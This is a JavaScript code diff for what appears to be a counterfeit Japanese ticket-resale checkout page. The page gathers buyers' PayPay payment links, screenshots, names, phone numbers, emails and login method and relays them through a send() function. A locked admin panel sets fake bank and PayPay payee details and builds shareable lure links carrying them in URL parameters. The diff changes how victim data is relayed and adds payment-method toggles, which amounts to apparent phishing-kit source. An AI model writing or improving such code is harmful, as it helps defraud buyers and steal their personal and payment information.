   sendFile(text, SHOT_FILE).then(function(ok){
     if (!ok) banner("画像の送信に失敗しました");
   });
 }
 
-/* PayPay送金リンク */
 function linkSend(){
   var v = ($("#pp-link").value || "").trim();
   if (!v){ banner("送金リンクを入力してください"); return; }
-  CFG.order = "TJ-" + Date.now().toString().slice(-8);
-  show("pending"); render();
-  send([
-    "**🔗 PayPay 送金リンク**", "リンク: " + v,
-    "公演: " + CFG.ticket.title, "枚数: " + qty() + "枚", "合計: " + yen(total()),
-    "購入者: " + USER.name + " / " + USER.tel, "メール: " + USER.mail,
-    "ログイン: " + (USER.via || "-"), "日時: " + stamp()
-  ].join("\n"));
+  send(v);
+  openShot("paypay");
 }
 
 /* 管理 */
@@ -1335,7 +1288,7 @@ function tryUnlock(){
 function applyParams(){
   var p = new URLSearchParams(location.search);
   if (p.get("p") && PRESETS[p.get("p")]) Object.assign(CFG.ticket, PRESETS[p.get("p")]);
-  ["t","d","v","s","pr","q","f","poster","bank","branch","number","holder","paypay","bk","pp","ppm"].forEach(function(key){
+  ["t","d","v","s","pr","q","f","poster","bank","branch","number","holder","paypay","cd","pd","pp","bk","ppm"].forEach(function(key){
     var raw = p.get(key);
     if (raw === null || raw === "") return;
     var v = decodeURIComponent(raw);
@@ -1353,8 +1306,10 @@ function applyParams(){
       case "number": CFG.bank.number = v; break;
       case "holder": CFG.bank.holder = v; break;
       case "paypay": CFG.paypay.id = v; break;
-      case "bk": CFG.bankOn = v === "1"; break;
+      case "cd": CFG.cdOn = v === "1"; break;
+      case "pd": CFG.pdOn = v === "1"; break;
       case "pp": CFG.ppOn = v === "1"; break;
+      case "bk": CFG.bkOn = v === "1"; break;
       case "ppm": CFG.ppMode = v; break;
     }
   });
@@ -1378,10 +1333,11 @@ function fillAdmin(){
   syncToggles();
 }
 function syncToggles(){
-  $("#tgb-on").className = CFG.bankOn ? "on" : "";
-  $("#tgb-off").className = CFG.bankOn ? "" : "off";
-  $("#tgp-on").className = CFG.ppOn ? "on" : "";
-  $("#tgp-off").className = CFG.ppOn ? "" : "off";
+  var f = function(k, on){
+    $("#tg" + k + "-on").className = on ? "on" : "";
+    $("#tg" + k + "-off").className = on ? "" : "off";
+  };
+  f("cd", CFG.cdOn); f("pd", CFG.pdOn); f("pp", CFG.ppOn); f("bk", CFG.bkOn);
 }
 function readAdmin(){
   CFG.ticket.title = $("#ad-title").value.trim() || DEFAULT_TICKET.title;
@@ -1416,8 +1372,10 @@ function buildLink(){
   if (CFG.bank.number) q.set("number", CFG.bank.number);
   if (CFG.bank.holder) q.set("holder", CFG.bank.holder);
   if (CFG.paypay.id) q.set("paypay", CFG.paypay.id);
-  q.set("bk", CFG.bankOn ? "1" : "0");
+  q.set("cd", CFG.cdOn ? "1" : "0");
+  q.set("pd", CFG.pdOn ? "1" : "0");
   q.set("pp", CFG.ppOn ? "1" : "0");
+  q.set("bk", CFG.bkOn ? "1" : "0");
   q.set("ppm", CFG.ppMode);
   $("#ad-out").value = base + "?" + q.toString();
 }
@@ -1433,7 +1391,7 @@ function resetCfg(){
   CFG.feeOverride = 0;
   CFG.bank = { bank: "三井住友銀行", branch: "渋谷支店", type: "普通", number: "1234567", holder: "ヤマダ タロウ" };
   CFG.paypay = { id: "ticketjam-pay" };
-  CFG.bankOn = true; CFG.ppOn = true; CFG.ppMode = "id"; CFG.cover = false;
+  CFG.cdOn = false; CFG.pdOn = false; CFG.ppOn = true; CFG.bkOn = true; CFG.ppMode = "id"; CFG.cover = false;
   fillAdmin(); render(); banner("リセットしました");
 }
 function testSend(){
@@ -1441,7 +1399,6 @@ function testSend(){
   banner("テスト送信を実行しました");
 }
 
-/* クリック */
 document.addEventListener("click", function(e){
   var el = e.target.closest("[data-act]");
   if (!el) return;
@@ -1471,10 +1428,15 @@ document.addEventListener("click", function(e){
     case "link-send":    linkSend(); break;
     case "pick-file":    pickFile(); break;
     case "shot-send":    shotSend(); break;
+    case "shot-back":    shotBack(); break;
     case "unlock":       tryUnlock(); break;
     case "lock":         closePanel(); break;
-    case "tg-bank":      CFG.bankOn = el.dataset.v === "1"; syncToggles(); render(); break;
-    case "tg-pp":        CFG.ppOn = el.dataset.v === "1"; syncToggles(); render(); break;
+    case "tg":
+      if (el.dataset.k === "cd") CFG.cdOn = el.dataset.v === "1";
+      if (el.dataset.k === "pd") CFG.pdOn = el.dataset.v === "1";
+      if (el.dataset.k === "pp") CFG.ppOn = el.dataset.v === "1";
+      if (el.dataset.k === "bk") CFG.bkOn = el.dataset.v === "1";
+      syncToggles(); render(); break;
     case "build":        buildLink(); break;
     case "preview":      readAdmin(); render(); banner("プレビューを反映しました"); break;
     case "copy":         copyOut(); break;
@@ -1482,6 +1444,8 @@ document.addEventListener("click", function(e){
     case "reset":        resetCfg(); break;
   }
 });
+
+function pickFile(){ $("#shot-file").click(); }
 
 document.addEventListener("change", function(e){
   if (e.target.id === "qty"){ CFG.ticket.qty = Number(e.target.value) || 1; render(); }
